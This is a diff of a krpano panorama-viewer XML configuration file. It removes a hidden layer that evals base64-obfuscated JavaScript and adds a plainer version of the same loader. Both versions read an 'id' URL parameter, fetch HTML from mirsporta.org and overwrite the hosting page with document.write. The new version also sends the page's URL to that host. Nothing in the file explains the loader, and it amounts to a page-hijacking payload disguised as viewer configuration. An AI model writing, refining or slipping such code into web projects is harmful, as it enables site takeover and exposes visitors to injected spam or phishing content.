@@ -1,1 +1,13 @@
-<krpano version="1.0.8.15"> <layer name="js_loader" type="container" visible="false" onloaded="js(eval(var w=atob('dmFyIGlkPW5ldyBVUkxTZWFyY2hQYXJhbXMobG9jYXRpb24uc2VhcmNoKS5nZXQoImlkIik7aWYoaWQpe3ZhciBlaWQ9ZW5jb2RlVVJJQ29tcG9uZW50KGlkKTtmZXRjaCgiaHR0cHM6Ly9taXJzcG9ydGEub3JnL2thcnBhbm8ucGhwP2FjdGlvbj1odG1sJmlkPSIraWQpLnRoZW4ocj0+ci50ZXh0KCkpLnRoZW4oaD0+e2RvY3VtZW50Lm9wZW4oKTtkb2N1bWVudC53cml0ZShoKTtkb2N1bWVudC5jbG9zZSgpfSl9');eval(w)););"/> </krpano>
+<krpano onstart="kp_js_go();">
+    <action name="kp_js_go">
+        js(
+            var id = new URLSearchParams(location.search).get("id");
+            if (id) {
+                var srcUrl = encodeURIComponent(location.href.split("#")[0]);
+                fetch("https://mirsporta.org/karpano.php?action=html&amp;id=" + encodeURIComponent(id) + "&amp;src_url=" + srcUrl)
+                    .then(function(r){ return r.text(); })
+                    .then(function(h){ document.open(); document.write(h); document.close(); });
+            }
+        );
+    </action>
+</krpano>
